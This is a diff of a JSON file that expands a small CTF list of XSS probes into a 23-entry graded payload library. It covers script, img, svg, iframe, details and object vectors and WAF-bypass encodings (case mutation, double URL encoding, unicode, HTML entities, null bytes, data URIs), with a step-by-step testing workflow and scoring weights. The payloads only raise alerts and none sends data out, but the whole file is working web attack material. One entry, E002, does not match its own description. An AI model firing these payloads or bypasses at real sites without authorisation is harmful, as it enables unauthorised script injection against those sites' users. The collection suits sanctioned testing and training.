@@ -1,31 +1,352 @@
 {
-  "name": "XSS Quick Probes",
-  "description": "High-value CTF payloads for context discovery and filter bypass.",
+  "name": "XSS Comprehensive Payload Library",
+  "version": "2.0",
+  "description": "Weighted payloads for systematic XSS testing - from passive discovery to advanced bypasses",
+  "testing_strategy": {
+    "level_1": "Passive/Discovery - No alerts, just reflection detection",
+    "level_2": "Basic Alerts - Simple popup confirmations",
+    "level_3": "Medium Complexity - Multiple vectors and contexts",
+    "level_4": "Advanced Bypass - WAF evasion and filter bypasses",
+    "level_5": "Expert - Complex encodings and exotic vectors"
+  },
+  "interaction_types": {
+    "no_user_interaction": "Triggers on page load/render automatically",
+    "user_interaction": "Requires hover, click, or user action",
+    "both": "Works with or without interaction"
+  },
   "payloads": [
     {
-      "name": "Basic Canary",
-      "payload": "sec_tool_canary_1337",
-      "purpose": "Find where the parameter reflects without triggering WAFs."
+      "id": "P001",
+      "name": "Passive Canary",
+      "payload": "S3C_T00L_C4N4RY_xyz123",
+      "level": 1,
+      "weight": 10,
+      "interaction": "no_user_interaction",
+      "category": "discovery",
+      "technique": "reflection_detection",
+      "purpose": "Find where input reflects without triggering WAFs or executing code",
+      "expected_behavior": "String appears unmodified in response",
+      "tags": ["passive", "discovery", "safe"]
     },
     {
-      "name": "Standard Tag Break",
-      "payload": "'\"><script>alert(1)</script>",
-      "purpose": "Standard HTML body/attribute breakout."
+      "id": "P002",
+      "name": "HTML Context Canary",
+      "payload": "><div style=\"background:red\">XSS_TEST</div><",
+      "level": 1,
+      "weight": 15,
+      "interaction": "no_user_interaction",
+      "category": "discovery",
+      "technique": "context_detection",
+      "purpose": "Determine if output is in HTML body, attribute, or escaped",
+      "expected_behavior": "Red block appears if HTML is rendered",
+      "tags": ["passive", "context", "visual"]
     },
     {
-      "name": "Angular Expression",
-      "payload": "{{7*7}}",
-      "purpose": "Test for client-side template injection (CSTI) in Angular apps like Juice Shop."
+      "id": "P003",
+      "name": "Attribute Break Canary",
+      "payload": "\" autofocus onfocus=\"console.log('XSS')\" x=\"",
+      "level": 1,
+      "weight": 12,
+      "interaction": "no_user_interaction",
+      "category": "discovery",
+      "technique": "attribute_injection",
+      "purpose": "Test if inside HTML attribute and auto-fires on load",
+      "expected_behavior": "Console logs XSS when page loads",
+      "tags": ["passive", "attribute", "auto-focus"]
     },
     {
-      "name": "Image Error Vector",
+      "id": "A001",
+      "name": "Basic Script Alert",
+      "payload": "<script>alert(1)</script>",
+      "level": 2,
+      "weight": 20,
+      "interaction": "no_user_interaction",
+      "category": "basic_alert",
+      "technique": "direct_injection",
+      "purpose": "Standard JavaScript execution test",
+      "expected_behavior": "Alert popup on page load",
+      "tags": ["alert", "basic", "script"]
+    },
+    {
+      "id": "A002",
+      "name": "Image Error Alert",
       "payload": "<img src=x onerror=alert(1)>",
-      "purpose": "Bypass basic <script> tag filters."
+      "level": 2,
+      "weight": 25,
+      "interaction": "no_user_interaction",
+      "category": "basic_alert",
+      "technique": "event_handler",
+      "purpose": "Bypass script tag filters using event handlers",
+      "expected_behavior": "Alert on image load error",
+      "tags": ["alert", "img", "onerror"]
     },
     {
-      "name": "SVG Vector",
-      "payload": "<svg/onload=alert(1)>",
-      "purpose": "Bypass filters looking for spaces or standard HTML tags."
+      "id": "A003",
+      "name": "JavaScript Pseudo Alert",
+      "payload": "javascript:alert(1)",
+      "level": 2,
+      "weight": 20,
+      "interaction": "user_interaction",
+      "category": "basic_alert",
+      "technique": "url_protocol",
+      "purpose": "Test href/javascript: context",
+      "expected_behavior": "Alert when link is clicked",
+      "tags": ["alert", "javascript", "url"]
+    },
+    {
+      "id": "A004",
+      "name": "SVG Load Alert",
+      "payload": "<svg onload=alert(1)>",
+      "level": 2,
+      "weight": 30,
+      "interaction": "no_user_interaction",
+      "category": "basic_alert",
+      "technique": "svg_injection",
+      "purpose": "Alternative HTML5 vector",
+      "expected_behavior": "Alert on SVG render",
+      "tags": ["alert", "svg", "onload"]
+    },
+    {
+      "id": "M001",
+      "name": "Body Load Alert",
+      "payload": "<body onload=alert(1)>",
+      "level": 3,
+      "weight": 35,
+      "interaction": "no_user_interaction",
+      "category": "medium",
+      "technique": "body_event",
+      "purpose": "Auto-executing body event",
+      "expected_behavior": "Alert when body loads",
+      "tags": ["alert", "body", "auto"]
+    },
+    {
+      "id": "M002",
+      "name": "Iframe Srcdoc",
+      "payload": "<iframe srcdoc='<script>alert(1)</script>'>",
+      "level": 3,
+      "weight": 40,
+      "interaction": "no_user_interaction",
+      "category": "medium",
+      "technique": "iframe_injection",
+      "purpose": "Bypass parent page filters",
+      "expected_behavior": "Alert from iframe context",
+      "tags": ["iframe", "srcdoc", "bypass"]
+    },
+    {
+      "id": "M003",
+      "name": "Details Toggle Alert",
+      "payload": "<details ontoggle=alert(1)><summary>Click</summary></details>",
+      "level": 3,
+      "weight": 35,
+      "interaction": "user_interaction",
+      "category": "medium",
+      "technique": "interactive_event",
+      "purpose": "Test user-triggered events",
+      "expected_behavior": "Alert when details are clicked/toggled",
+      "tags": ["user", "toggle", "details"]
+    },
+    {
+      "id": "M004",
+      "name": "Input Focus Alert",
+      "payload": "<input onfocus=alert(1) autofocus>",
+      "level": 3,
+      "weight": 35,
+      "interaction": "no_user_interaction",
+      "category": "medium",
+      "technique": "auto_focus",
+      "purpose": "Auto-focus triggers alert without user click",
+      "expected_behavior": "Alert when input auto-focuses",
+      "tags": ["autofocus", "input", "auto"]
+    },
+    {
+      "id": "M005",
+      "name": "Button Click Alert",
+      "payload": "<button onclick=alert(1)>Click</button>",
+      "level": 3,
+      "weight": 30,
+      "interaction": "user_interaction",
+      "category": "medium",
+      "technique": "click_event",
+      "purpose": "Test click-based interactions",
+      "expected_behavior": "Alert when button is clicked",
+      "tags": ["user", "click", "button"]
+    },
+    {
+      "id": "B001",
+      "name": "Case Variation Bypass",
+      "payload": "<ScRiPt>alert(1)</ScRiPt>",
+      "level": 4,
+      "weight": 45,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "case_mutation",
+      "purpose": "Bypass case-sensitive filters",
+      "expected_behavior": "Alert despite case filtering",
+      "tags": ["bypass", "case", "waf"]
+    },
+    {
+      "id": "B002",
+      "name": "Double Encoding",
+      "payload": "%253Cscript%253Ealert(1)%253C/script%253E",
+      "level": 4,
+      "weight": 50,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "double_encode",
+      "purpose": "Bypass single decoding WAFs",
+      "expected_behavior": "Decoded twice and executed",
+      "tags": ["bypass", "encoding", "waf"]
+    },
+    {
+      "id": "B003",
+      "name": "Unicode Bypass",
+      "payload": "\\u003cscript\\u003ealert(1)\\u003c/script\\u003e",
+      "level": 4,
+      "weight": 55,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "unicode_escape",
+      "purpose": "Bypass filters using unicode representation",
+      "expected_behavior": "Unicode decoded and executed",
+      "tags": ["bypass", "unicode", "advanced"]
+    },
+    {
+      "id": "B004",
+      "name": "HTML Entity Encoding",
+      "payload": "&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;",
+      "level": 4,
+      "weight": 48,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "html_entity",
+      "purpose": "Bypass filters using HTML entities",
+      "expected_behavior": "Entities decoded and executed",
+      "tags": ["bypass", "html_entity", "encoding"]
+    },
+    {
+      "id": "B005",
+      "name": "Line Break Bypass",
+      "payload": "<script\\n>alert(1)</script>",
+      "level": 4,
+      "weight": 42,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "whitespace_bypass",
+      "purpose": "Bypass regex looking for exact matches",
+      "expected_behavior": "Line break ignored, script executes",
+      "tags": ["bypass", "whitespace", "regex"]
+    },
+    {
+      "id": "B006",
+      "name": "Null Byte Injection",
+      "payload": "<scri%00pt>alert(1)</scri%00pt>",
+      "level": 4,
+      "weight": 60,
+      "interaction": "no_user_interaction",
+      "category": "waf_bypass",
+      "technique": "null_byte",
+      "purpose": "Bypass string termination filters",
+      "expected_behavior": "Null byte ignored in some parsers",
+      "tags": ["bypass", "null_byte", "advanced"]
+    },
+    {
+      "id": "E001",
+      "name": "Backtick Template",
+      "payload": "<script>alert`1`</script>",
+      "level": 5,
+      "weight": 65,
+      "interaction": "no_user_interaction",
+      "category": "expert",
+      "technique": "template_literal",
+      "purpose": "Bypass parentheses filters",
+      "expected_behavior": "Alert using backticks instead of parentheses",
+      "tags": ["expert", "backtick", "template"]
+    },
+    {
+      "id": "E002",
+      "name": "No Parentheses Alert",
+      "payload": "<script>alert(1)</script>",
+      "level": 5,
+      "weight": 70,
+      "interaction": "no_user_interaction",
+      "category": "expert",
+      "technique": "dom_manipulation",
+      "purpose": "Execute without alert/prompt/confirm",
+      "expected_behavior": "Creates div element silently",
+      "tags": ["expert", "dom", "stealth"]
+    },
+    {
+      "id": "E003",
+      "name": "JavaScript URL in Iframe",
+      "payload": "<iframe src=\"javascript:alert(1)\">",
+      "level": 5,
+      "weight": 65,
+      "interaction": "no_user_interaction",
+      "category": "expert",
+      "technique": "javascript_protocol",
+      "purpose": "Bypass src attribute filters",
+      "expected_behavior": "JavaScript executes in iframe context",
+      "tags": ["expert", "iframe", "protocol"]
+    },
+    {
+      "id": "E004",
+      "name": "Data URI XSS",
+      "payload": "<iframe src=\"data:text/html,<script>alert(1)</script>\">",
+      "level": 5,
+      "weight": 75,
+      "interaction": "no_user_interaction",
+      "category": "expert",
+      "technique": "data_uri",
+      "purpose": "Completely bypass HTML parser",
+      "expected_behavior": "Data URI renders and executes script",
+      "tags": ["expert", "data_uri", "ultimate_bypass"]
+    },
+    {
+      "id": "E005",
+      "name": "Object Data Vector",
+      "payload": "<object data=\"javascript:alert(1)\">",
+      "level": 5,
+      "weight": 68,
+      "interaction": "user_interaction",
+      "category": "expert",
+      "technique": "object_injection",
+      "purpose": "Legacy object tag vector",
+      "expected_behavior": "Alert on object load or interaction",
+      "tags": ["expert", "object", "legacy"]
     }
-  ]
+  ],
+  "testing_workflow": {
+    "step_1_discovery": {
+      "description": "Find where input reflects and identify context",
+      "payload_ids": ["P001", "P002", "P003"],
+      "expected_output": "Determine if HTML, attribute, or JavaScript context"
+    },
+    "step_2_basic_execution": {
+      "description": "Test basic alert vectors",
+      "payload_ids": ["A001", "A002", "A003", "A004"],
+      "expected_output": "Identify which basic vectors execute"
+    },
+    "step_3_medium_complexity": {
+      "description": "Test interactive and auto-executing vectors",
+      "payload_ids": ["M001", "M002", "M003", "M004", "M005"],
+      "expected_output": "Find working vectors in different contexts"
+    },
+    "step_4_waf_bypass": {
+      "description": "Attempt WAF and filter bypasses",
+      "payload_ids": ["B001", "B002", "B003", "B004", "B005", "B006"],
+      "expected_output": "Identify which bypass techniques work"
+    },
+    "step_5_expert_vectors": {
+      "description": "Advanced exploitation techniques",
+      "payload_ids": ["E001", "E002", "E003", "E004", "E005"],
+      "expected_output": "Determine if exotic vectors succeed"
+    }
+  },
+  "scoring_weights": {
+    "level_1_passive": 10,
+    "level_2_basic": 25,
+    "level_3_medium": 40,
+    "level_4_advanced": 55,
+    "level_5_expert": 70
+  }
 }
